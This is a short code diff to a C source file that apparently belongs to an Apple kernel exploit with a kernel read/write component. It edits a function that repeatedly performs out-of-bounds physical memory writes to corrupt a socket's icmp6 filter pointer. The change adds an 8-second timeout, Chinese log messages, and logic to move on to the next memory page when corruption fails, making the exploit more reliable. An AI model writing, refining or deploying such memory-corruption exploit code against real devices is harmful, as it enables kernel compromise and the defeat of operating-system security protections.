@@ -8,6 +8,7 @@
 #include <string.h>
 #include <sys/fileport.h>
 #include <sys/socket.h>
+#include <time.h>
 #include <unistd.h>
 
 #include "krw.h"
@@ -226,21 +227,39 @@ kern_return_t find_and_corrupt_socket(mach_port_t memory_object, mach_vm_offset_
             u_int32_t icmp6_filt[8];
         };
     */
+    /* 看门狗：整个腐蚀循环最多 8 秒，超时放弃（避免主线程卡死 → 系统看门狗重启） */
+    struct timespec cw_t0, cw_now;
+    clock_gettime(CLOCK_MONOTONIC, &cw_t0);
+    bool corrupted = false;
     for (int corrupt_try = 0; corrupt_try < 64; corrupt_try++) {
+        clock_gettime(CLOCK_MONOTONIC, &cw_now);
+        if ((cw_now.tv_sec - cw_t0.tv_sec) >= 8) {
+            LOG_ERR("corrupt: 看门狗超时 8s（第 %d/64 次），放弃本页", corrupt_try);
+            break;
+        }
+        if ((corrupt_try % 8) == 0) {
+            LOG_K("corrupt try %d/64", corrupt_try);
+        }
         // write
         if (physical_oob_write_mo(memory_object, seeking_offset, g_ctx.oob_size, g_ctx.oob_offset, write_buffer) != KERN_SUCCESS) {
-            return KERN_FAILURE;
+            LOG_ERR("corrupt: 第 %d 次写失败，放弃本页", corrupt_try);
+            break;
         }
         // read info back to check if we really corrupted
         if (physical_oob_read_mo_with_retry(memory_object, seeking_offset, g_ctx.oob_size, g_ctx.oob_offset, read_buffer) != KERN_SUCCESS) {
-            return KERN_FAILURE;
+            LOG_ERR("corrupt: 第 %d 次读回失败，放弃本页", corrupt_try);
+            break;
         }
         uint64_t new_icmp6filter = 0;
         memcpy(&new_icmp6filter, read_buffer + pcb_start_offset + offsets.inpcb_icmp6filt, sizeof(new_icmp6filter));
         if (new_icmp6filter == inp_list_next_pointer + offsets.inpcb_icmp6filt) {
             LOG("target corrupted: %#llx", new_icmp6filter);
+            corrupted = true;
             break;
         }
+    }
+    if (!corrupted) {
+        LOG_K("corrupt: 本页未成功，返回上层继续扫下一页");
     }
 
     // convert back to fd
